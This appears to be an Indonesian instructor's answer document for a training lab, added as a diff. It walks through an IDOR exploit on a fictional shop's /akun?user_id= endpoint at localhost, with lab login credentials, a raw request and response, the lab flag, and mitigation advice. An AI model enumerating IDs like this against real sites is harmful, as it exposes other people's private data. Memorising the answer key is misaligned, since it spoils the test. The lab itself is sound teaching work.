@@ -1,0 +1,78 @@
+================================================================================
+POC LAB 2 — ULASAN + IDOR DASAR (QUERY PARAMETER)
+================================================================================
+Tingkat Kesulitan : Mudah
+Poin Dasar        : 200 Poin
+Target Endpoint   : GET /akun?user_id=<id>
+Tipe Kerentanan   : Insecure Direct Object Reference (Query Parameter)
+Status Akses      : DOKUMEN INTERNAL INSTRUKTUR / GURU (OFFLINE ONLY)
+================================================================================
+
+[1. PENJELASAN KERENTANAN]
+Pada halaman profil akun NusaMart (/akun), aplikasi membaca parameter query string
+`user_id` langsung dari URL tanpa memvalidasi apakah user_id tersebut sesuai
+dengan session pengguna yang sedang login.
+
+Akibatnya:
+Pengguna biasa (misal: Budi dengan user_id=2) dapat membaca profil, nomor telepon,
+alamat email, dan data/catatan internal seluruh pengguna terdaftar dengan hanya
+mengganti angka pada URL `?user_id=X`.
+
+[2. LANGKAH-LANGKAH EKSPLOITASI (POC)]
+1. Buka browser atau Mini Repeater.
+2. Login sebagai akun peserta biasa:
+   Username : budi
+   Password : nusa2026
+3. Akses menu 'Akun' pada web target:
+   http://127.0.0.1:9000/akun (atau lewat Mini Repeater di port 8081)
+4. Perhatikan URL yang terbuka:
+   http://127.0.0.1:9000/akun?user_id=2
+5. Lakukan enumerasi (mengubah angka user_id secara berurutan):
+   - user_id=1 : Akun Admin
+   - user_id=3 : Akun Siti
+   - user_id=4 : Akun Rina (TARGET VULNERABILITY)
+6. Akses URL:
+   GET /akun?user_id=4
+7. Amati tampilan profil Rina. Pada bagian "Catatan", terdapat box khusus:
+   "Catatan internal akun: FLAG{profil_query_id_tanpa_cek}"
+
+[3. RAW HTTP REQUEST & RESPONSE]
+--- REQUEST ---
+GET /akun?user_id=4 HTTP/1.1
+Host: 127.0.0.1:9000
+Cookie: session=<cookie_budi>
+User-Agent: Mozilla/5.0 (X11; Linux x86_64)
+
+--- RESPONSE (HTTP/1.1 200 OK) ---
+...
+<div class="col card" style="flex:1.4">
+  <h2>Rina Wulandari</h2>
+  <div class="muted small">@rina · ID akun #4</div>
+  <dl class="kv">
+    <dt>Email</dt><dd>rina@tokonusa.id</dd>
+    <dt>Telepon</dt><dd>0813-4455-6677</dd>
+    <dt>Kota</dt><dd>Bandung</dd>
+    <dt>Peran</dt><dd>user</dd>
+  </dl>
+  <h3>Catatan</h3>
+  <div class="flagbox">
+    <div class="small muted">Catatan internal akun:</div>
+    <code>FLAG{profil_query_id_tanpa_cek}</code>
+  </div>
+</div>
+...
+
+[4. FLAG & VERIFIKASI]
+Flag : FLAG{profil_query_id_tanpa_cek}
+Submit di : Portal Peserta (port 5000) -> Menu Akun / Submit Flag -> LAB 2
+
+[5. REKOMENDASI PERBAIKAN (MITIGASI)]
+- Jangan mengambil ID pengguna dari query string klien untuk menampilkan data sensitif.
+- Gunakan identitas yang tersimpan aman pada session server:
+  target_id = session.get("user_id")
+- Jika memang membutuhkan akses profil publik, pisahkan antara data publik
+  (nama, avatar) dan data privat (email, telepon, catatan_internal) dengan
+  pengecekan otorisasi ketat:
+  if target_id != session.get("user_id"):
+      sembunyikan_data_privat()
+================================================================================
